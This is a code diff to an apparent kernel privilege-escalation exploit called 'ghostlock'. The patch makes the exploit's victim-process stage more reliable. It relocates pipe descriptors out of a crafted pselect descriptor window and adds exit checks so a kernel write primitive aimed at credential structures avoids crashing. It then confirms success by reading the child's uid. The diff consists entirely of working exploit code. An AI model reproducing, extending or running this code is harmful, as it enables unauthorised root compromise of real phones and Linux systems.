@@ -7,10 +7,13 @@
 #include "session/victim_process.hpp"
 
 #include "attack/ops.hpp"
+#include "kernel/constants.hpp"
 #include "session/exploit_session.hpp"
 #include "support/native_resource.hpp"
 
 #include <array>
+#include <cerrno>
+#include <sys/wait.h>
 
 namespace ghostlock::session::victim {
     /* rooted exits kfree the static init_cred (w2 stores it with no
@@ -167,17 +170,71 @@ namespace ghostlock::session::victim {
         park_child_process_forever();
     }
 
+    /* pass12 (PR#960 fix 3): Move a victim pipe end above the select route's
+     * descriptor window. The route only closes/replaces fds below
+     * PSELECT_ROUTE_NFDS (the crafted fd_sets carry those bits), and
+     * select() ignores fds >= nfds. Requiring FD_SETSIZE (1024) needlessly
+     * failed when RLIMIT_NOFILE was 1024. */
+    static int32_t move_above_select_route(int32_t fd) {
+        const int32_t high = fcntl(
+            fd, F_DUPFD, static_cast<int32_t>(kernel::PSELECT_ROUTE_NFDS));
+        if (high < 0) {
+            pr_warning("victim fd relocation failed fd=%d errno=%d\n", fd, errno);
+            return -1;
+        }
+        (void) close(fd);
+        return high;
+    }
+
     static pid_t spawn_child(VictimContext &p) {
-        std::array<int32_t, 2> p1{}, p2{}, p3{};
-        if (pipe(p1.data()) < 0 || pipe(p2.data()) < 0 || pipe(p3.data()) < 0) return -1;
+        std::array<int32_t, 2> p1{-1, -1}, p2{-1, -1}, p3{-1, -1};
+        auto close_pipes = [&]() noexcept {
+            for (std::array<int32_t, 2> *pair : {&p1, &p2, &p3}) {
+                for (int32_t &fd : *pair) {
+                    if (fd >= 0) (void) close(fd);
+                    fd = -1;
+                }
+            }
+        };
+        if (pipe(p1.data()) < 0) return -1;
+        if (pipe(p2.data()) < 0) {
+            close_pipes();
+            return -1;
+        }
+        if (pipe(p3.data()) < 0) {
+            close_pipes();
+            return -1;
+        }
+        /* Only the parent-side ends need protection: the child's copies are
+         * private to the child and never touched by the route. */
+        const int32_t cmd_write = move_above_select_route(p2[1]);
+        if (cmd_write < 0) {
+            close_pipes();
+            return -1;
+        }
+        p2[1] = cmd_write;
+        const int32_t uid_read = move_above_select_route(p3[0]);
+        if (uid_read < 0) {
+            close_pipes();
+            return -1;
+        }
+        p3[0] = uid_read;
         p.task_read.reset(p1[0]);
         p.task_write.reset(p1[1]);
-        p.cmd_read.reset(p2[0]);
         p.cmd_write.reset(p2[1]);
+        p.cmd_read.reset(p2[0]);
         p.uid_read.reset(p3[0]);
         p.uid_write.reset(p3[1]);
         pid_t child = fork();
-        if (child < 0) return -1;
+        if (child < 0) {
+            p.task_read.reset();
+            p.task_write.reset();
+            p.cmd_write.reset();
+            p.cmd_read.reset();
+            p.uid_read.reset();
+            p.uid_write.reset();
+            return -1;
+        }
         if (child == 0) {
             child_main(p);
             _exit(1);
@@ -239,11 +296,52 @@ namespace ghostlock::session::victim {
 
     int32_t verify_w2_stage(void *context) {
         auto *stage = static_cast<struct w2_stage_context *>(context);
-        if (write(stage->pipes.cmd_write.get(), "C", 1) != 1) return 0;
+        /* pass12 (PR#960 fix 3): tri-state contract - positive success, zero
+         * retryable, negative terminal. A victim that already exited leaves its
+         * task address gone; writing through it again would be a UAF, so the
+         * stage must stop instead of retrying. */
+        if (stage->pipes.child() > 0) {
+            int32_t st = 0;
+            errno = 0;
+            pid_t w = waitpid(stage->pipes.child(), &st, WNOHANG);
+            if (w == stage->pipes.child()) {
+                pr_warning("W2 verify: victim already exited status=0x%x\n", st);
+                stage->pipes.mark_child_exited();
+                return -1;
+            }
+            if (w < 0 && errno == ECHILD) {
+                pr_warning("W2 verify: victim was already reaped\n");
+                stage->pipes.mark_child_exited();
+                return -1;
+            }
+        }
+        errno = 0;
+        ssize_t cw = write(stage->pipes.cmd_write.get(), "C", 1);
+        if (cw != 1) {
+            pr_warning("W2 verify: cmd write ret=%zd errno=%d\n", cw, errno);
+            /* The child/task address may already be gone; a further W2 write
+             * through it would touch freed or reused kernel memory. */
+            if (errno == EBADF || errno == EPIPE || errno == ESRCH) return -1;
+            return 0;
+        }
 
         uint32_t child_uid = 9999;
-        if (read(stage->pipes.uid_read.get(), &child_uid, sizeof(child_uid)) !=
-            static_cast<ssize_t>(sizeof(child_uid))) {
+        /* Bounded non-blocking read: a victim that died after the write would
+         * otherwise park the whole stage (and heat the phone) forever. */
+        const int32_t uid_fd = stage->pipes.uid_read.get();
+        const int32_t flags = fcntl(uid_fd, F_GETFL, 0);
+        if (flags >= 0) (void) fcntl(uid_fd, F_SETFL, flags | O_NONBLOCK);
+        ssize_t nr = -1;
+        for (int32_t i = 0; i < 200; i++) {
+            errno = 0;
+            nr = read(uid_fd, &child_uid, sizeof(child_uid));
+            if (nr == static_cast<ssize_t>(sizeof(child_uid))) break;
+            if (nr < 0 && errno != EAGAIN && errno != EWOULDBLOCK) break;
+            usleep(10000);
+        }
+        if (flags >= 0) (void) fcntl(uid_fd, F_SETFL, flags);
+        if (nr != static_cast<ssize_t>(sizeof(child_uid))) {
+            pr_warning("W2 verify: uid read ret=%zd errno=%d\n", nr, errno);
             return 0;
         }
         pr_info("child uid = %u\n", child_uid);
